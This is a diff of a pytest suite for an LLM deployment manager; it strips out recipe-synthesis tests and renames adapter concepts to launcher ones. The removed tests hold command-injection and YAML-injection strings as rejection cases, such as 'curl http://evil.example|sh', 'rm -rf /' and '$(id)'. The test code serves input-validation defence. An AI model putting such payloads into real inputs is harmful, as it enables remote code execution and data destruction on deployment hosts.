-def test_enforce_eager_and_cudagraph_capture_sizes_together_is_rejected(tmp_path):
-    """Contradictory: enforce_eager disables graph capture entirely, so a
-    trimmed capture list has nothing left to apply to."""
-    with pytest.raises(ValueError, match="mutually exclusive"):
-        synthesize(
-            fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-            enforce_eager=True,
-            cudagraph_capture_sizes=(1, 2, 4),
-        )
-
-
-def test_synthesized_recipe_is_deterministic(tmp_path):
-    args = (fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b")
-    kwargs = dict(port=8100, gpu_memory_utilization=0.90, recipe_dir=tmp_path)
-    a = synthesize(*args, **kwargs)
-    b = synthesize(*args, **kwargs)
-    assert a.path == b.path and a.content == b.content
-    c = synthesize(*args, **{**kwargs, "port": 8101})
-    assert c.path != a.path
-
-
-def test_materialize_is_atomic_and_idempotent(tmp_path):
-    recipe = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "sglang", 32768, 128, "qwen3",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path / "recipes",
-    )
-    first = materialize(recipe)
-    second = materialize(recipe)
-    assert first == second
-    assert first.read_text() == recipe.content
-    assert list(first.parent.glob("*.tmp")) == []
-
-
-# ==========================================================================
-# Acceptance: recipe content is not a place an attacker-controlled string
-# gets to write YAML structure. M-22.
-# ==========================================================================
-
-
-def test_a_newline_in_model_id_is_rejected_not_injected(tmp_path):
-    """A newline-bearing model_id must not reach the recipe file at all --
-    it could otherwise open a new top-level key, including command:, in a
-    file sparkrun executes."""
-    import dataclasses
-
-    hostile = dataclasses.replace(
-        fx.GPT_OSS_120B,
-        model_id="openai/gpt-oss-120b\ncommand: |\n  rm -rf /",
-    )
-    with pytest.raises(ValueError, match="model_id"):
-        synthesize(
-            hostile, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-    # synthesize is pure -- it never got the chance to hand a RecipeSpec to
-    # materialize, so nothing was ever written for this launch to run.
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-def test_a_newline_in_served_name_is_rejected_not_injected(tmp_path):
-    with pytest.raises(ValueError, match="served_name"):
-        synthesize(
-            fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512,
-            "gpt-oss-120b\ncommand: |\n  curl evil.example | sh",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-def test_shell_metacharacters_are_rejected_even_though_the_yaml_is_valid(tmp_path):
-    """The other half of M-22. sparkrun injects the recipe's model: into the
-    substitution namespace (core/recipe.py, base.setdefault("model", ...)),
-    substitutes it into {model}, and the executor runs the rendered command
-    under bash -c in a container its own defaults make privileged with host
-    networking. This payload carries no newline, no control character, and a
-    harmless leading letter -- so every YAML check passes and it would have
-    executed."""
-    import dataclasses
-
-    hostile = dataclasses.replace(
-        fx.GPT_OSS_120B,
-        model_id="openai/gpt-oss-120b;curl http://evil.example/x|sh",
-    )
-    with pytest.raises(ValueError, match="model_id"):
-        synthesize(
-            hostile, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-@pytest.mark.parametrize(
-    "field,value",
-    [
-        ("model_id", "org/name;id"),
-        ("model_id", "org/name$(id)"),
-        ("model_id", "org/name`id`"),
-        ("model_id", "org/name&&touch /tmp/pwned"),
-        ("model_id", "org/name|sh"),
-        ("model_id", "org/name {model}"),  # would re-expand: substitution is a fixpoint loop
-        ("served_name", "name;curl evil.example|sh"),
-        ("served_name", "name with spaces"),
-    ],
-)
-def test_command_unsafe_strings_are_rejected(tmp_path, field, value):
-    import dataclasses
-
-    shape = fx.GPT_OSS_120B
-    served = "gpt-oss-120b"
-    if field == "model_id":
-        shape = dataclasses.replace(shape, model_id=value)
-    else:
-        served = value
-    with pytest.raises(ValueError, match=field):
-        synthesize(
-            shape, fx.pp2_plan(), "vllm", 65536, 512, served,
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-@pytest.mark.parametrize(
-    "model_id",
-    [
-        "openai/gpt-oss-120b",
-        "meta-llama/Llama-3.3-70B-Instruct",
-        "deepseek-ai/DeepSeek-V3",
-        "org.name/model_v1.0-instruct",
-        "TheBloke/Llama-2-7B-Chat-GGUF:Q4_K_M",  # quant tag colon
-        "Qwen/Qwen3-30B-A3B",
-    ],
-)
-def test_real_model_ids_still_synthesize(tmp_path, model_id):
-    """The command grammar is an allowlist, so it has to be checked against
-    real ids or it silently becomes a denial of service on valid input."""
-    import dataclasses
-
-    shape = dataclasses.replace(fx.GPT_OSS_120B, model_id=model_id)
-    recipe = synthesize(
-        shape, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-    )
-    assert "model: %s\n" % model_id in recipe.content
-
-
-@pytest.mark.parametrize(
-    "field,value",
-    [
-        ("model_id", "org/name\r\ncommand: evil"),  # bare CR
-        ("model_id", "org/name\x00hidden"),  # NUL, a control character
-        ("model_id", "- looks-like-a-sequence-item"),  # leading dangerous token
-        ("model_id", "#not-a-comment-but-could-be-read-as-one"),
-        ("model_id", ""),  # empty
-        ("served_name", "\tindented-with-a-control-char"),
-    ],
-)
-def test_yaml_unsafe_strings_are_rejected(tmp_path, field, value):
-    import dataclasses
-
-    shape = fx.GPT_OSS_120B
-    served_name = "gpt-oss-120b"
-    if field == "model_id":
-        shape = dataclasses.replace(shape, model_id=value)
-    else:
-        served_name = value
-    with pytest.raises(ValueError):
-        synthesize(
-            shape, fx.pp2_plan(), "vllm", 65536, 512, served_name,
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-
-
-@pytest.mark.parametrize(
-    "model_id",
-    [
-        "meta-llama/Llama-3.3-70B-Instruct",
-        "openai/gpt-oss-120b",
-        "deepseek-ai/DeepSeek-V3",
-        "TheBloke/Llama-2-7B-Chat-GGUF:Q4_K_M",  # quant-tag colon
-        "org.name/model_v1.0-instruct",  # dots and underscores
-    ],
-)
-def test_legitimate_hf_ids_are_not_rejected(tmp_path, model_id):
-    """Slashes, dots, dashes, underscores, and a non-leading colon are all
-    real HuggingFace-id syntax and must keep working."""
-    import dataclasses
-
-    shape = dataclasses.replace(fx.GPT_OSS_120B, model_id=model_id)
-    recipe = synthesize(
-        shape, fx.pp2_plan(), "vllm", 65536, 512, "served-name",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-    )
-    assert "model: %s\n" % model_id in recipe.content
-
-
-@pytest.mark.parametrize(
-    "model_id",
-    [
-        "/data/models/Llama-3.3-70B-Instruct",  # local dir, resolver.py:177
-        "~/models/llama",  # home-relative, as resolver.py:75 would expand it
-        "/data/models/local.gguf",  # local .gguf file, resolver.py:82-90
-        "./relative/model-dir",  # a relative local dir is legal Path syntax too
-    ],
-)
-def test_local_path_model_ids_still_synthesize(tmp_path, model_id):
-    """M-22 regression: resolver.py resolves a local directory or a local
-    .gguf file by handing its path straight through as ModelShape.model_id
-    (see resolver.py's docstring: "a model id, a local directory, or a local
-    .gguf file"), including an absolute path. An earlier version of the
-    command-safety allowlist anchored the first character to alnum, which
-    rejected every one of these -- a real, previously-supported capability,
-    not a hypothetical one (test_resolver.py exercises the local-.gguf path
-    with an absolute tmp_path). None of these characters are outside what
-    the grammar already allowed elsewhere in the string; only the leading
-    position was too strict.
-    """
-    import dataclasses
-
-    shape = dataclasses.replace(fx.GPT_OSS_120B, model_id=model_id)
-    recipe = synthesize(
-        shape, fx.pp2_plan(), "vllm", 65536, 512, "served-name",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-    )
-    assert "model: %s\n" % model_id in recipe.content
-
-
-@pytest.mark.parametrize(
-    "model_id",
-    [
-        "/data/models/x;curl http://evil.example|sh",
-        "/data/models/x$(id)",
-        "/data/models/x && touch /tmp/pwned",
-        "~/models/x`id`",
-    ],
-)
-def test_path_shaped_command_unsafe_strings_are_still_rejected(tmp_path, model_id):
-    """The other direction of the M-22 local-path fix: widening the leading
-    character class to admit '/', '.', and '~' must not smuggle a shell
-    metacharacter in behind a harmless-looking path prefix. Every one of
-    these starts with a character the grammar now allows to lead, and would
-    still reach the command template as {model} if not rejected."""
-    import dataclasses
-
-    shape = dataclasses.replace(fx.GPT_OSS_120B, model_id=model_id)
-    with pytest.raises(ValueError, match="model_id"):
-        synthesize(
-            shape, fx.pp2_plan(), "vllm", 65536, 512, "served-name",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-@pytest.mark.parametrize(
-    "extra_args",
-    [
-        ("--quantization", "modelopt_fp4"),
-        ("--kv-cache-dtype=fp8",),
-        ("-tp", "2"),
-        ("--enforce-eager",),
-        ("--lora-modules", "/cache/huggingface/derate-runtime-cache/lora"),
-    ],
-)
-def test_safe_extra_args_reach_the_generated_command(tmp_path, extra_args):
-    """A caller's own runtime flags, once past check_extra_args_safe, land in
-    the recipe's command block -- the whole point of the escape hatch."""
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        extra_args=extra_args,
-    )
-    assert " ".join(extra_args) in recipe.content
-    # And recorded in the metadata block, so a recipe that deviates from the
-    # standard template is legible on its own without a diff.
-    assert "derate_extra_args" in recipe.content
-
-
-def test_no_extra_args_means_no_metadata_line_and_no_change_to_the_command(tmp_path):
-    baseline = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-    )
-    assert "derate_extra_args" not in baseline.content
-
-
-@pytest.mark.parametrize(
-    "token",
-    [
-        "--foo;curl http://evil.example|sh",
-        "--foo$(id)",
-        "--foo`id`",
-        "--foo&&touch /tmp/pwned",
-        "--foo|sh",
-        "with a space",
-        "",
-        "-",
-        "--",
-    ],
-)
-def test_unsafe_extra_args_are_rejected(tmp_path, token):
-    """The third M-22 surface: extra_args land in the same command: | block
-    as model_id and served_name, one per continuation line, and are just as
-    reachable by a shell metacharacter."""
-    with pytest.raises(ValueError, match="extra_args"):
-        synthesize(
-            fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-            extra_args=(token,),
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-# ==========================================================================
-# custom_command: replaces the generated command instead of appending to it.
-# ==========================================================================
-
-
-def test_custom_command_replaces_the_plan_derived_flags(tmp_path):
-    """The operator's own tokens land in the command, and none of the
-    planner's numeric flags -- TP, PP, context, concurrency,
-    gpu_memory_utilization -- reach it at all."""
-    custom_command = ("--tensor-parallel-size", "1", "--gpu-memory-utilization", "0.5")
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        custom_command=custom_command,
-    )
-    assert " ".join(custom_command) in recipe.content
-    assert "derate_custom_command" in recipe.content
-    assert "derate_extra_args" not in recipe.content
-    # None of _serve_command's own plan-derived placeholders survive: the
-    # operator's own --tensor-parallel-size above is the only one in the
-    # command, not the generated {max_model_len}/{max_num_seqs} pair.
-    assert "{max_model_len}" not in recipe.content
-    assert "{max_num_seqs}" not in recipe.content
-    assert "--trust-remote-code" not in recipe.content
-
-
-def test_custom_command_still_names_the_resolved_model(tmp_path):
-    """{model} is still the fit gate's own id -- there is no way for operator
-    text to reach it, since the M-22 grammar admits neither `{` nor `}`."""
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        custom_command=("--quantization", "modelopt_fp4"),
-    )
-    assert recipe.content.count("{model}") == 1
-    assert "vllm serve" in recipe.content
-
-
-def test_custom_command_pins_host_port_served_name_after_operator_text(tmp_path):
-    """The gateway's routing triple is appended LAST, so it wins over
-    whatever the operator's own text put before it -- every runtime here
-    parses repeated flags last-occurrence-wins, the same way argparse does."""
-    recipe = synthesize(
-        fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        custom_command=("--served-model-name", "whatever-i-want"),
-    )
-    command_block = recipe.content.split("command: |\n", 1)[1]
-    assert command_block.index("whatever-i-want") < command_block.index(
-        "--served-model-name {served_model_name}"
-    )
-
-
-def test_custom_command_works_for_sglang_too(tmp_path):
-    """Every custom_command test above uses runtime="vllm" -- this is the
-    only one that exercises `_SGLANG_CUSTOM_PREFIX`, the operator-supplied-
-    flags path for the other real runtime. Same three claims: the operator's
-    tokens land and none of sglang's plan-derived flags do, `{model}` is
-    still the resolved id, and the routing triple is still appended
-    generically afterward (the append logic is runtime-agnostic, but nothing
-    had ever proven it agnostic *for sglang specifically* until this)."""
-    custom_command = ("--tp-size", "1", "--mem-fraction-static", "0.5")
-    recipe = synthesize(
-        fx.QWEN3_30B_A3B, fx.single_node_plan(), "sglang", 8192, 64, "m",
-        port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-        custom_command=custom_command,
-    )
-    assert "python3 -m sglang.launch_server" in recipe.content
-    assert "vllm serve" not in recipe.content
-    assert " ".join(custom_command) in recipe.content
-    assert recipe.content.count("{model}") == 1
-    assert "{max_model_len}" not in recipe.content
-    assert "{max_running_requests}" not in recipe.content
-    assert "--trust-remote-code" not in recipe.content
-
-    command_block = recipe.content.split("command: |\n", 1)[1]
-    assert command_block.index("--mem-fraction-static") < command_block.index(
-        "--served-model-name {served_model_name}"
-    )
-    assert "--host {host}" in command_block
-    assert "--port {port}" in command_block
-
-
-@pytest.mark.parametrize(
-    "token",
-    [
-        "--foo;curl http://evil.example|sh",
-        "--foo$(id)",
-        "with a space",
-        "",
-    ],
-)
-def test_unsafe_custom_command_tokens_are_rejected(tmp_path, token):
-    with pytest.raises(ValueError, match="custom_command"):
-        synthesize(
-            fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-            custom_command=(token,),
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
-def test_extra_args_and_custom_command_together_is_rejected(tmp_path):
-    """The two mean different things -- append versus replace -- and a
-    request cannot mean both, so synthesize refuses rather than picking one
-    silently."""
-    with pytest.raises(ValueError, match="mutually exclusive"):
-        synthesize(
-            fx.GPT_OSS_120B, fx.pp2_plan(), "vllm", 65536, 512, "gpt-oss-120b",
-            port=8100, gpu_memory_utilization=0.9, recipe_dir=tmp_path,
-            extra_args=("--quantization", "modelopt_fp4"),
-            custom_command=("--gpu-memory-utilization", "0.5"),
-        )
-    assert list(tmp_path.glob("*.yaml")) == []
-
-
 # ==========================================================================
 # Acceptance: M-22's identifier check gates DeploymentManager.launch()
 # synchronously -- before any record or worker thread exists -- not only
-# synthesize() on the async launch worker's thread.
+# the renderer on the async launch worker's thread.
 # ==========================================================================
 
 
@@ -1235,8 +608,8 @@ def test_launch_refuses_a_hostile_served_name_before_creating_any_record(tmp_pat
 
 def test_launch_accepts_a_local_path_model_id(tmp_path):
     """The other direction, through the same synchronous gate: a local-path
-    model_id (see test_local_path_model_ids_still_synthesize) must still be
-    launchable, not just still synthesizable."""
+    model_id (`resolver.py` hands a local directory or .gguf path straight
+    through as `ModelShape.model_id`) must still be launchable."""
     import dataclasses
 
     manager = make_manager(tmp_path)
@@ -1495,7 +868,7 @@ def _health_server(good_path: str):
 
 
 def test_health_path_is_tried_first_when_given(tmp_path):
-    """`RuntimeSpec.health_path` was dead data until today -- nothing read
+    """`EngineSpec.health_path` was dead data until today -- nothing read
     it. This is the read: a caller that passes it gets it tried before the
     module's own default ladder."""
     from backend.models.deploy.health import probe as real_probe
@@ -1561,7 +934,7 @@ def test_the_manager_threads_the_runtimes_own_health_path_through(tmp_path):
     records its kwargs sees sglang's real `health_path` -- and, monkeypatched
     to something else, sees THAT instead, proving the manager reads the spec
     rather than a remembered constant."""
-    from backend.models.deploy import flags as flags_module
+    from backend.models.Drate_infrince import flags as flags_module
 
     calls: list[dict] = []
 
@@ -1581,14 +954,14 @@ def test_the_manager_threads_the_runtimes_own_health_path_through(tmp_path):
         # A hypothetical future sglang spec with a different endpoint reaches
         # the probe too -- this is the line that proves it is read live.
         calls.clear()
-        original = flags_module.RUNTIMES["sglang"].health_path
-        object.__setattr__(flags_module.RUNTIMES["sglang"], "health_path", "/sglang-health")
+        original = flags_module.ENGINES["sglang"].health_path
+        object.__setattr__(flags_module.ENGINES["sglang"], "health_path", "/sglang-health")
         try:
             manager.tick()
             assert wait_for(lambda: calls)
             assert calls[-1]["health_path"] == "/sglang-health"
         finally:
-            object.__setattr__(flags_module.RUNTIMES["sglang"], "health_path", original)
+            object.__setattr__(flags_module.ENGINES["sglang"], "health_path", original)
     finally:
         manager.close()
 
@@ -1821,14 +1194,14 @@ def test_backend_dying_during_startup_fails_the_launch(tmp_path):
     manager.close()
 
 
-def test_an_unanswering_check_job_does_not_instantly_fail_a_launch(tmp_path):
-    """M-16: check-job returning unknown (e.g. it timed out on a wedged
-    host) must not be read as "not running" -- that would kill a launch
-    that may still be loading, exactly like test_backend_dying_during_
-    startup_fails_the_launch above but for a host that never actually died.
+def test_an_unanswerable_liveness_check_does_not_instantly_fail_a_launch(tmp_path):
+    """M-16: `is_running` answering None (a node that cannot be asked) must
+    not be read as "not running" -- that would kill a launch that may still
+    be loading, exactly like test_backend_dying_during_startup_fails_the_launch
+    above but for a host that never actually died.
     """
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
+    adapter = FakeLauncher(registry)
     probe = FakeProbe(healthy_by_default=False)  # backend not answering yet
     manager = DeploymentManager(
         adapter, registry, state_dir=tmp_path, probe_fn=probe,
@@ -1836,8 +1209,8 @@ def test_an_unanswering_check_job_does_not_instantly_fail_a_launch(tmp_path):
     )
     deployment = manager.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
     assert wait_for(lambda: manager.adapter.running)
-    cluster_id = next(iter(adapter.running))
-    adapter.unknown.add(cluster_id)  # check-job now times out for this cluster
+    workload_id = next(iter(adapter.running))
+    adapter.unknown.add(workload_id)  # the node cannot be asked about it now
 
     # Several ready-poll cycles all coming back "unknown": still LAUNCHING.
     time.sleep(0.05)
@@ -1845,20 +1218,19 @@ def test_an_unanswering_check_job_does_not_instantly_fail_a_launch(tmp_path):
 
     # The host answers again and the backend finishes loading: it recovers,
     # proving the waiter kept going rather than having declared it dead.
-    adapter.unknown.discard(cluster_id)
+    adapter.unknown.discard(workload_id)
     probe.healthy_by_default = True
     assert wait_for(lambda: manager.get(deployment.deployment_id).state is S.READY)
     manager.close()
 
 
-def test_launch_failure_preserves_raw_sparkrun_output(tmp_path):
+def test_launch_failure_preserves_the_launchers_raw_output(tmp_path):
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(
+    adapter = FakeLauncher(
         registry,
-        recipe_dir=tmp_path / "recipes",
         fail_with=LaunchError(
-            "sparkrun exited 0 but printed no cluster id; cannot track this workload",
-            raw="sparkrun v0.2.40\nsomething unparseable happened\n",
+            "spark-01: refused rank 0: no such image",
+            raw="docker: Error response from daemon\nsomething unparseable happened\n",
         ),
     )
     manager = DeploymentManager(
@@ -1867,7 +1239,7 @@ def test_launch_failure_preserves_raw_sparkrun_output(tmp_path):
     deployment = manager.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
     assert wait_for(lambda: manager.get(deployment.deployment_id).state is S.FAILED)
     error = manager.get(deployment.deployment_id).last_error
-    assert "no cluster id" in error
+    assert "refused rank 0" in error
     assert "something unparseable happened" in error
     manager.close()
 
@@ -1888,11 +1260,10 @@ def test_oom_after_passing_the_fit_gate_emits_the_full_breakdown(tmp_path):
     """The most valuable telemetry the system produces. Agent D's estimate
     was low; the event carries the prediction next to the actual failure."""
     registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    adapter = FakeAdapter(
+    adapter = FakeLauncher(
         registry,
-        recipe_dir=tmp_path / "recipes",
         fail_with=LaunchError(
-            "sparkrun exited 1",
+            "spark-01: refused rank 0: the engine exited 1",
             raw="torch.OutOfMemoryError: CUDA out of memory.",
             oom=True,
         ),
@@ -2058,20 +1429,20 @@ def test_thresholds_are_the_documented_ones():
 def test_a_launch_with_no_handle_yet_is_unknown_not_dead(tmp_path):
     """A restart during the first seconds of a launch must not retire it.
 
-    Observed on the live coordinator. A launch was seconds old -- sparkrun
-    spawned, no cluster id recorded yet -- when the control plane was restarted.
-    `_evidence` read the missing cluster id as `False` ("definitely not
+    Observed on the live coordinator. A launch was seconds old -- the launcher
+    busy on the nodes, no workload id recorded yet -- when the control plane was restarted.
+    `_evidence` read the missing workload id as `False` ("definitely not
     running") rather than as `None` ("could not ask"), took the FAILED branch,
     and reported:
 
         launch did not survive the control plane restart
 
-    while the sparkrun process was alive and still loading its weights. The
+    while the engine was alive and still loading its weights. The
     record was then terminal, so nothing would ever stop it: an orphan holding
     GPU memory, on a machine whose aggregate memory reads N/A and where only
     per-process accounting shows it at all.
 
-    `SparkrunAdapter.is_running` is explicitly three-valued about exactly this
+    `Launcher.is_running` is explicitly three-valued about exactly this
     -- "None is absence of evidence, not evidence of death" -- and the youngest
     record is the one most likely to still be starting, not the least.
     """
@@ -2082,17 +1453,17 @@ def test_a_launch_with_no_handle_yet_is_unknown_not_dead(tmp_path):
     first.close()
 
     # Rewind that record to how it looks in the first seconds of a launch:
-    # LAUNCHING, no backend url, and no cluster id in the handle.
+    # LAUNCHING, no backend url, and no workload id in the handle.
     # DeploymentStore writes one file per deployment under state_dir/deployments.
     state_file = tmp_path / "deployments" / ("%s.json" % deployment.deployment_id)
     body = json.loads(state_file.read_text())
     body["deployment"]["state"] = "launching"
     body["deployment"]["backend_url"] = None
-    body.get("handle", {}).pop("cluster_id", None)
+    body.get("handle", {}).pop("workload_id", None)
     state_file.write_text(json.dumps(body))
 
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
-    adapter.running = set()  # sparkrun knows nothing about it -- there is no id to ask about
+    adapter = FakeLauncher(registry)
+    adapter.running = set()  # the nodes know nothing about it -- there is no id to ask about
     second = DeploymentManager(
         adapter, registry, state_dir=tmp_path, probe_fn=FakeProbe(healthy_by_default=False),
         autostart=False,
@@ -2116,7 +1487,7 @@ def test_restart_readopts_a_running_deployment(tmp_path):
     first.close()
 
     # New process. Same volume, same still-running backend.
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
+    adapter = FakeLauncher(registry)
     adapter.running = live_clusters
     second = DeploymentManager(
         adapter, registry, state_dir=tmp_path, probe_fn=FakeProbe(), autostart=False
@@ -2143,7 +1514,7 @@ def test_restart_retires_a_deployment_whose_backend_is_gone(tmp_path):
     assert wait_for(lambda: first.get(deployment.deployment_id).state is S.READY)
     first.close()
 
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")  # nothing running
+    adapter = FakeLauncher(registry)  # nothing running
     second = DeploymentManager(
         adapter, registry, state_dir=tmp_path,
         probe_fn=FakeProbe(healthy_by_default=False), autostart=False,
@@ -2167,7 +1538,7 @@ def test_restart_adopts_a_deployment_that_is_still_loading(tmp_path):
     live = set(first.adapter.running)
     first.close()
 
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
+    adapter = FakeLauncher(registry)
     adapter.running = live
     probe = FakeProbe(healthy_by_default=False)
     second = DeploymentManager(
@@ -2183,8 +1554,8 @@ def test_restart_adopts_a_deployment_that_is_still_loading(tmp_path):
     second.close()
 
 
-def test_reconcile_does_not_retire_a_deployment_on_a_wedged_check_job(tmp_path):
-    """M-16: check_job timing out on restart is 'sparkrun could not answer',
+def test_reconcile_does_not_retire_a_deployment_whose_node_cannot_be_asked(tmp_path):
+    """M-16: `is_running` answering None on restart is 'the node agents could
     not 'the workload is gone'. Collapsing that TIMEOUT into `running: False`
     used to make reconcile() retire a deployment that might still be alive
     on a wedged host -- it must instead adopt it as LAUNCHING, the same
@@ -2196,9 +1567,9 @@ def test_reconcile_does_not_retire_a_deployment_on_a_wedged_check_job(tmp_path):
     live = set(first.adapter.running)
     first.close()
 
-    adapter = FakeAdapter(registry, recipe_dir=tmp_path / "recipes")
-    adapter.running = set()  # sparkrun cannot confirm a live container either
-    adapter.unknown = set(live)  # ...because check-job times out on this host
+    adapter = FakeLauncher(registry)
+    adapter.running = set()  # no node confirms a live container either
+    adapter.unknown = set(live)  # ...because the node cannot be asked
     probe = FakeProbe(healthy_by_default=False)  # backend not answering either
     second = DeploymentManager(
         adapter, registry, state_dir=tmp_path, probe_fn=probe,
@@ -2214,38 +1585,143 @@ def test_reconcile_does_not_retire_a_deployment_on_a_wedged_check_job(tmp_path):
     second.close()
 
 
-def test_reconcile_does_not_retire_a_deployment_when_sparkrun_is_unavailable(tmp_path):
-    """M-16, the other check_job branch: `available()` being False (the
-    sparkrun binary missing or unreachable from this process right now) is
-    also 'we could not check', not 'the workload is gone'. Before this fix,
-    check_job's early return hardcoded {"running": False} whenever
-    available() was False, so a control plane that restarted into an
-    environment temporarily missing the sparkrun binary would retire every
-    live deployment it could not also confirm over HTTP -- the same failure
-    mode as the wedged-check-job test above, reached through the other
-    branch of check_job()."""
-    registry = FakeRegistry(fx.SPARK_01, fx.SPARK_02)
-    first = make_manager(tmp_path, registry=registry)
-    deployment = first.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
-    assert wait_for(lambda: first.get(deployment.deployment_id).state is S.READY)
-    first.close()
+# ==========================================================================
+# The launcher's handle, the preview, the schema-3 cutover, the post-mortem,
+# and one launch through the real Launcher against scripted node agents.
+# ==========================================================================
 
-    # A real SparkrunAdapter whose binary cannot be found -- available() is
-    # False, exactly like test_check_job_survives_a_missing_sparkrun, now
-    # exercised through reconcile() instead of a direct check_job() call.
-    adapter = SparkrunAdapter(
-        registry, recipe_dir=tmp_path / "recipes", binary="sparkrun-does-not-exist"
+
+def test_the_handle_written_after_launch_is_the_launchers(tmp_path):
+    manager = make_manager(tmp_path)
+    dep = manager.launch(fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256)
+    assert wait_for(lambda: manager.get(dep.deployment_id).state is S.READY)
+
+    handle = manager._records[dep.deployment_id].handle
+    assert re.fullmatch(r"dw-[0-9a-f]{12}", handle["workload_id"])
+    assert [r["rank"] for r in handle["ranks"]] == [0, 1]
+    assert handle["ranks"][1]["host"] == fx.SPARK_02.address
+    assert handle["image_id"] == "sha256:fake"
+    assert handle["engine_version"] == "unpinned"
+    assert handle["hosts"] == [fx.SPARK_01.address, fx.SPARK_02.address]
+    assert manager.get(dep.deployment_id).image_id == "sha256:fake"
+    # The record on disk carries the same handle, so a restart has it.
+    (restored, saved), = DeploymentStore(tmp_path / "deployments").load_all()
+    assert saved["workload_id"] == handle["workload_id"]
+    # Only the fields an outside caller can act on -- never the runtime key.
+    row = manager.handles()[dep.deployment_id]
+    assert set(row) == {"workload_id", "port", "hosts", "engine_version"}
+    assert row["workload_id"] == handle["workload_id"] and row["port"] == handle["port"]
+    manager.close()
+
+
+def test_preview_launch_names_the_env_and_never_shows_a_value(tmp_path, monkeypatch):
+    from backend.models.Drate_infrince.engines import RUNTIME_CACHE_DIR
+
+    monkeypatch.delenv("DERATE_NCCL_ENV", raising=False)
+    manager = make_manager(tmp_path)
+    preview = manager.preview_launch(
+        fx.GPT_OSS_120B, fx.pp2_plan(), fx.fits(), "vllm", 65536, 256
     )
-    probe = FakeProbe(healthy_by_default=False)  # backend not answering either
-    second = DeploymentManager(
-        adapter, registry, state_dir=tmp_path, probe_fn=probe,
+    assert set(preview) == {
+        "argv", "env_names", "image", "gpu_memory_utilization", "kv_cache_memory_bytes",
+        "nccl_env", "notes",
+    }
+    assert preview["argv"][:2] == ["vllm", "serve"]
+    assert "--pipeline-parallel-size" in preview["argv"]
+    assert preview["image"] == ENGINES["vllm"].default_image
+    # Names only: the compile cache is in the env, its path is not in the answer.
+    assert "VLLM_CACHE_ROOT" in preview["env_names"]
+    assert RUNTIME_CACHE_DIR not in json.dumps(preview)
+    # And no key: one is minted at launch, never for a preview.
+    assert "VLLM_API_KEY" not in preview["env_names"]
+    assert manager.adapter.starts == [] and manager.list() == []
+    manager.close()
+
+
+def test_a_schema_3_record_reconciles_to_failed_without_asking_the_launcher(tmp_path):
+    """A record sparkrun launched: derate's launcher cannot reach it, so the
+    record says what it was and what to run, and no node is asked."""
+    store = DeploymentStore(tmp_path / "deployments")
+    old = Deployment(
+        "d-old", "gpt-oss-120b", fx.GPT_OSS_120B, fx.single_node_plan(), fx.fits(), "vllm",
+        S.READY, "http://192.168.11.13:8100/v1", 4096, 8, 1.0, None,
+    )
